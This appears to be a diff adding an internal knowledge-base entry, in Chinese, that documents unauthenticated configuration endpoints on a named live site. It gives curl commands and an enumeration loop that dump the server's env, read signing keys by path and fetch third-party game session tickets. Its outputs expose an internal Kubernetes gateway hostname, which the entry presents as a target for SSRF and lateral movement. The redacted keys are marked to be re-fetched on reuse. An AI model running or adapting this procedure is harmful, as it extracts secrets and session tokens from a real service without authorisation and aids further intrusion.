@@ -1,0 +1,111 @@
+# 2g93.cc /api/pub/* 零认证配置读取（/api/pub/env 一发全量 env + /api/pub/all 任意键 + /api/pub/thirdGame 票据）
+
+## 原理
+`/api/pub/*` 是 nginx 前置 + SvelteKit SSR 主站背后的只读公共配置出口，三个 handler 均未做鉴权：
+- `GET /api/pub/env`：**直接返回整份 env 对象**（单发 ≈635B JSON、17 个键），不需要知道任何键名，是三者里成本最低的一发。
+- `GET /api/pub/all?paths=<命名空间.键>`：按点号路径从服务端已加载的配置对象里取值并回 `[值]`，无鉴权、无键名白名单。
+- `GET /api/pub/thirdGame`：回吐第三方游戏会话票据 `authCenter.token` 与固定 `cuid` / `requestId`。
+
+`/api/pub/all` 的返回语义天然构成存在性判别器（四态，2026-11-10 补全）：
+| 情况 | 回显 |
+|---|---|
+| root（命名空间）不存在 | HTTP 500 |
+| root 存在、键存在且有值 | HTTP 200 + `[值]` |
+| root/键存在但值为 null（如 payConfig/callbackConfig 这类未加载配置对象） | HTTP 200 + `[null]`（实测 len=6） |
+| 键存在但为空串 | HTTP 200 + `[""]` |
+
+`/api/pub/env` 还**不消费 `x-tenant-code`**：连打 LJTY / 9BYL / 008U 三发（间隔 4s），正文逐字节恒为 `"tenant":"2GAMXPJ"`；同刻 `/clientapi/LIVE-MEMBER/noauth/tenant/getBaseConfig` 加 `x-tenant-code: LJTY` 即回 `data.id=89 / tenantCode=LJTY`（对照组），说明租户头本身有效，只是 env 出口不按头选租户 —— 该配置对象是全局单例，不是按租户下发。
+
+> 与 kb#642 的关系：kb#642 走"主站 SSR 内联 base64 配置块、客户端解码"；本条走"服务端 /api/pub/* 按需读取"。同一目标、同一批字段的不同利用点，两端口径可互相印证。
+
+## 前置条件
+- 匿名即可，无需账号 / token / cookie
+- 目标存在 `/api/pub/*`（nginx 前置 + SvelteKit SSR 前端，响应头 `x-sveltekit-page: true`）
+- UA 伪装 Chrome（如 Chrome/131）；python 侧建议 `verify=False` 并容忍单次 SSL EOF（同连接限速，失败后隔 6–9s 重试即可）
+
+## 复现步骤
+
+### 1. 三态基线，建立判别器（确认是真实 API 前缀而非 SPA 回落）
+```bash
+curl -s -k -D - "https://2g93.cc/api/zzqx9k7f"
+# HTTP/2 404 / content-type: text/plain; charset=UTF-8 / content-length: 13 / server: nginx / x-req-id: <...>
+# body="404 Not Found"  → /api/* 是真实后端前缀
+
+curl -s -k -o /dev/null -D - "https://2g93.cc/zzqx9k7f"
+# HTTP/2 404 / content-type: text/html / content-length ≈43506 / x-sveltekit-page: true
+# → 普通路径被 SPA 兜底，只有 /api/* 才回真实语义
+```
+
+### 2. 最低成本一发：`GET /api/pub/env` 拿整份 env（2026-11-10 追加）
+```bash
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+curl -sk --noproxy '*' -A "$UA" -D - "https://2g93.cc/api/pub/env"
+```
+判据：HTTP 200 / len≈635 / Content-Type 未必标 JSON 但正文是 JSON 对象。实测 17 个键（凭据值按入库规范脱敏，复用时现取）：
+```json
+{"tenant":"2GAMXPJ","apiUrl":"http://live-app-gateway-h5.lj-prod","apiImUrl":"https://nim.4pgis65h.cc","md5Key":"<REDACTED>","imgUrl":"https://d1amlg258182v0.cloudfront.net","flutterUrl":"https://boidhfg.y5ulv9rd.com","imSocketUrl":"wss://chat-ws.rgcp690x.cc","socketUrl":"/clientws","agoraKey":"<REDACTED>","maintainUrl":"https://1e3np4.ey8n6zxo.com/chatwindow.aspx?siteId=65002253&planId=f25b8404-88bc-46a6-94cc-7de2b9adcac1","ui":"2GAMXPJ","theme":"blackGold","baidu":"","shareTrace":"","apiChatUrl":"https://gw2g.fo18f14.cc","xinstallKey":"","dcUrl":"https://tyzx-prod.9razz18a.cc"}
+```
+关键点：`apiUrl = http://live-app-gateway-h5.lj-prod` 是**内部 K8s 服务名**（非公网 DNS 命名），属内网拓扑泄露，可直接作为 SSRF / 内网横向的目标枚举输入。
+
+### 3. 主利用点：按 `命名空间.键` 读服务端配置树
+```bash
+curl -s -k -D - "https://2g93.cc/api/pub/all?paths=<命名空间.键>"
+```
+判据见上面四态表。已实测命中样例：
+```bash
+# 服务端 MD5 验签密钥（实测原值已脱敏，复用时现取）
+curl -s -k "https://2g93.cc/api/pub/all?paths=<md5Key 命名空间>.md5Key"
+# → [<REDACTED>]   ← 服务端验签密钥
+```
+同法读出：`agoraKey`、`apiUrl`（live-app-gateway-h5.lj-prod）、`tenant`（2GAMXPJ）。
+
+### 4. 同命名空间键枚举（2026-11-10 追加，负结论可直接复用）
+```bash
+for k in rateConfig baseConfig payConfig sysConfig paymentConfig callbackConfig tenantConfig; do
+  printf '%-16s ' "$k"
+  curl -sk --noproxy '*' -A "$UA" -o /dev/null -w '%{http_code} %{size_download}\n' \
+       "https://2g93.cc/api/pub/all?paths=$k"
+done
+```
+实测：`rateConfig` → 200/2500（10 档汇率表）；`baseConfig` → 200/2496（id=88 全量 100 字段租户配置）；`payConfig` / `sysConfig` / `paymentConfig` / `callbackConfig` / `tenantConfig` → **200 / len=6 / 正文 `[null]`**。
+⇒ 该站没有独立的支付/回调配置对象（`[null]` ≠ 不存在，不存在是 500）。找回调地址别在此处死磕，转 finance 侧接口或前端 bundle 的静态零引用判定（见 kb#302）。
+
+### 5. 租户头差分对照（证明"不消费头"而不是"头失效"，必做）
+```bash
+for t in LJTY 9BYL 008U; do
+  curl -sk --noproxy '*' -A "$UA" -H "x-tenant-code: $t" -w '\n[%{http_code} %{size_download}]\n' \
+       "https://2g93.cc/api/pub/env"
+done
+# 三发均 200 / 635B，正文逐字节同为 "tenant":"2GAMXPJ"
+
+# 对照组：同一租户头在真实消费它的接口上有效
+curl -sk --noproxy '*' -A "$UA" -H 'x-tenant-code: LJTY' -H "x-timestamp: $(date +%s%3N)" \
+     -H 'x-device-id: H5|a1b2c3d4e5f60718293a4b5c6d7e8f90' -H 'x-app-version: 2.5.1' -H 'x-channel: H5' \
+     -H 'app-info: {"os":"Android","channel":"ZH9B","clientVersion":"1.0.0"}' \
+     "https://2g93.cc/clientapi/LIVE-MEMBER/noauth/tenant/getBaseConfig"
+# → 200 / 2836B / data.id=89 / data.tenantCode=LJTY
+```
+判据：没有任何差异 ⇒ 不是"租户头被风控",而是该出口根本不消费租户头;也说明 env 配置是全局单例。
+
+### 6. 同族接口：第三方游戏会话票据泄露
+```bash
+curl -s -k -D - "https://2g93.cc/api/pub/thirdGame"
+# → 匿名返回第三方游戏会话票据 authCenter.token 与固定 cuid / requestId
+```
+
+## 失败时的常见原因
+- 请求落到 SPA 兜底页（text/html ≈43KB、`x-sveltekit-page: true`）→ 路径不是真实 API 前缀，换 `/api/pub/` 下端点
+- 返回 500 → 命名空间（root）不存在，不代表键不存在，换命名空间重试
+- 返回 `[null]`（len=6）→ 配置对象存在但未加载，**别误判成接口失效**；该站支付/回调配置全为此态
+- 只回 `[""]` 空值 → 键存在但未加载
+- 端点整体 404 → 目标换模板/下线 debug 接口，转用 kb#642 的 SSR 内联块路线取同一批字段
+- SSL EOF / 连接重置 → 同连接限速，隔 6–9s 重试；python 侧 `verify=False`
+- 别对返回的 `apiUrl`（`*.lj-prod` 内部服务名）/`dcUrl` 等第三方地址发起请求，越界且易触发告警
+
+## 影响边界（勿夸大）
+`md5Key` 早已在本站前端 bundle 中公开（kb#642 已定性为服务端用途但前端零消费点）；`agoraKey` 可能是客户端 appId 而非服务端密钥。本条最硬的产出是 **`live-app-gateway-h5.lj-prod` 这一内部 K8s 服务名/网关域名被匿名下发** → 内网拓扑暴露，可作为 SSRF / 内网横向的目标枚举输入；不要据此直接主张"凭据可接管"。
+
+## 价值
+- 一发 `/api/pub/env` 即可拿到服务端验签密钥素材 + 内部网关主机名 + 全套第三方接入地址，零成本、可脚本化
+- `/api/pub/all` 可交互、可定向枚举键空间（键名可从 `/api/pub/env` 与 kb#642 解出的 env 对象作字典），两端口径互证
+- `[null]` 负结论省掉在 `/api/pub/*` 上找支付/回调配置的弯路
